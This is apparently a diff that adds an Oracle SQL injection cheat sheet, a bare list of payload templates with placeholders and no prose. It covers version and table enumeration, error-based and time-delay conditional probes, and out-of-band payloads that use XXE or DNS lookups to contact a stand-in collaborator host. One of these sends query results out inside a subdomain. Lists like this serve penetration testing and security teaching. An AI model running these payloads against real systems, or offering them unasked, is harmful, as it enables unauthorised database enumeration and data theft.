@@ -1,0 +1,12 @@
+'foo'||'bar'
+SUBSTR('foobar', 4, 2)
+--comment
+SELECT banner FROM v$version SELECT version FROM v$instance
+SELECT * FROM all_tables SELECT * FROM all_tab_columns WHERE table_name = 'TABLE-NAME-HERE'
+SELECT CASE WHEN (YOUR-CONDITION-HERE) THEN TO_CHAR(1/0) ELSE NULL END FROM dual
+Does not support batched queries.
+dbms_pipe.receive_message(('a'),10)
+SELECT CASE WHEN (YOUR-CONDITION-HERE) THEN 'a'||dbms_pipe.receive_message(('a'),10) ELSE NULL END FROM dual
+SELECT EXTRACTVALUE(xmltype('<?xml version="1.0" encoding="UTF-8"?><!DOCTYPE root [ <!ENTITY % remote SYSTEM "http://BURP-COLLABORATOR-SUBDOMAIN/"> %remote;]>'),'/l') FROM dual
+SELECT UTL_INADDR.get_host_address('BURP-COLLABORATOR-SUBDOMAIN')
+SELECT EXTRACTVALUE(xmltype('<?xml version="1.0" encoding="UTF-8"?><!DOCTYPE root [ <!ENTITY % remote SYSTEM "http://'||(SELECT YOUR-QUERY-HERE)||'.BURP-COLLABORATOR-SUBDOMAIN/"> %remote;]>'),'/l') FROM dual
